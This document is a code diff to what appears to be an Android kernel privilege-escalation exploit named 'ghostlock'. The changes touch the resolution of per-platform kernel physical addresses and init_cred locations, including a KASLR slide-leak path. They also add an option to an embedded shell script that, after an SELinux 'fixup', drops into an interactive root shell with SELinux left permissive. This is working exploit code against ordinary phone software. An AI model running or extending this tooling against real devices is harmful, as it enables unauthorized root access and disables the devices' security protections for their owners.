@@ -14,6 +14,7 @@
 
 #include <algorithm>
 #include <array>
+#include <cerrno>
 #include <string>
 #include <string_view>
 #include <vector>
@@ -65,18 +66,29 @@ namespace ghostlock::attack {
         pr_info("debug.execution.end\n");
     }
 
-    /* Entries carry a phys load address only when measured; otherwise MTK uses
-     * the DRAM base, xring its constant, qcom its GKI version. */
+    /* Only an explicitly detected Qualcomm may fall back to the compiled
+     * physical pair (its GKI version); every other platform must carry both
+     * halves in the profile. */
     void resolve_profile_addresses(void) {
-        if (session::g_exploit_session.addresses.init(&session::g_exploit_session.profile) != 0)
+        if (session::g_exploit_session.addresses.init(&session::g_exploit_session.profile) != 0) {
+            pr_error("profile address resolution failed errno=%d: non-Qualcomm platforms "
+                     "require profile devices.phys.load and devices.phys.offset\n", errno);
             throw FatalError{};
+        }
         pr_info("soc: %s; kernel_phys_load=0x%llx\n",
                 session::g_exploit_session.addresses.soc_name(&session::g_exploit_session.profile),
                 (unsigned long long) session::g_exploit_session.addresses.phys_load());
-        pr_info("init_cred image=%016zx alias=%016zx\n",
-                (size_t) session::g_exploit_session.addresses.init_cred_image_addr(),
-                (size_t) session::g_exploit_session.addresses.data_alias(
-                    session::g_exploit_session.addresses.init_cred_image_addr()));
+        if (session::g_exploit_session.profile.has_slide_leak()) {
+            /* The pre-W1 trace leak commits the runtime slide before any
+             * image-relative write; the corrected alias is logged there. */
+            pr_info("init_cred image=%016zx alias=pending-slide-leak\n",
+                    (size_t) session::g_exploit_session.addresses.init_cred_image_addr());
+        } else {
+            pr_info("init_cred image=%016zx alias=%016zx\n",
+                    (size_t) session::g_exploit_session.addresses.init_cred_image_addr(),
+                    (size_t) session::g_exploit_session.addresses.data_alias(
+                        session::g_exploit_session.addresses.init_cred_image_addr()));
+        }
     }
 
     void install_profile(const profile::kernel_offsets &decoded) {
@@ -737,6 +749,17 @@ namespace ghostlock::attack {
             "  unload_switch_module\n"
             "}\n"
             "if [ \"$FIXUP_RC\" -eq 0 ]; then\n"
+            /* Root-shell debug arm (execute.sh --shell): the worker's stdio is
+             * a pty slave, so after the SELinux repair drop to an interactive
+             * root shell instead of loading a manager. SELinux stays
+             * permissive until reboot; `exit` ends the session. */
+            "  if [ \"${GHOSTLOCK_ROOT_SHELL:-0}\" = \"1\" ]; then\n"
+            "    echo \"[+] SELinux fixup rc=0\"\n"
+            "    echo \"[+] root shell: no handoff; SELinux stays permissive until reboot\"\n"
+            "    echo \"[+] root shell: type exit to end the session\"\n"
+            "    echo \"[*] root shell (no handoff)\" >>\"$LOG\"\n"
+            "    exec /system/bin/sh -i\n"
+            "  fi\n"
             /* The core dumps through the hook while still permissive, before
              * any manager's init can re-enforce and close the dump path. */
             "  handoff_run\n"
